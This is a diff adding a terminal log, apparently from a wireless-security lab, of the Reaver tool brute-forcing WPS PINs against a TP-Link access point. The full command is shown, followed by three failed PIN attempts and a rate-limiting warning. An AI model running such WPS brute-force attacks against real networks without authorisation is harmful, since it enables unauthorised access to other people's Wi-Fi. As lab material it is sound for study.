@@ -1,0 +1,68 @@
+ilabs@debian:~/Final/Wireless$ sudo reaver -i wlx503dd129edca -c 10 -b 40:AE:30:93:56:6C -vv
+
+Reaver v1.6.6 WiFi Protected Setup Attack Tool
+Copyright (c) 2011, Tactical Network Solutions, Craig Heffner <cheffner@tacnetsol.com>
+
+[+] Switching wlx503dd129edca to channel 10
+[+] Waiting for beacon from 40:AE:30:93:56:6C
+[+] Received beacon from 40:AE:30:93:56:6C
+[+] Vendor: RalinkTe
+[+] Trying pin "12345670"
+[+] Sending authentication request
+[+] Sending association request
+[+] Associated with 40:AE:30:93:56:6C (ESSID: TP-Link_566C)
+[+] Sending EAPOL START request
+[+] Received identity request
+[+] Sending identity response
+[+] Received identity request
+[+] Sending identity response
+[+] Received M1 message
+[+] Sending M2 message
+[+] Received identity request
+[+] Sending identity response
+[+] Received identity request
+[+] Sending identity response
+[+] Received M3 message
+[+] Sending M4 message
+[+] Received WSC NACK
+[+] Sending WSC NACK
+[+] Trying pin "00005678"
+[+] Sending authentication request
+[+] Sending association request
+[+] Associated with 40:AE:30:93:56:6C (ESSID: TP-Link_566C)
+[+] Sending EAPOL START request
+[+] Received identity request
+[+] Sending identity response
+[+] Received identity request
+[+] Sending identity response
+[+] Received M1 message
+[+] Sending M2 message
+[+] Received identity request
+[+] Sending identity response
+[+] Received identity request
+[+] Sending identity response
+[+] Received M3 message
+[+] Sending M4 message
+[+] Received WSC NACK
+[+] Sending WSC NACK
+[+] Trying pin "01235678"
+[+] Sending authentication request
+[+] Sending association request
+[+] Associated with 40:AE:30:93:56:6C (ESSID: TP-Link_566C)
+[+] Sending EAPOL START request
+[+] Received identity request
+[+] Sending identity response
+[+] Received identity request
+[+] Sending identity response
+[+] Received M1 message
+[+] Sending M2 message
+[+] Received identity request
+[+] Sending identity response
+[+] Received identity request
+[+] Sending identity response
+[+] Received M3 message
+[+] Sending M4 message
+[+] Received WSC NACK
+[+] Sending WSC NACK
+[!] WARNING: Detected AP rate limiting, waiting 60 seconds before re-checking
+
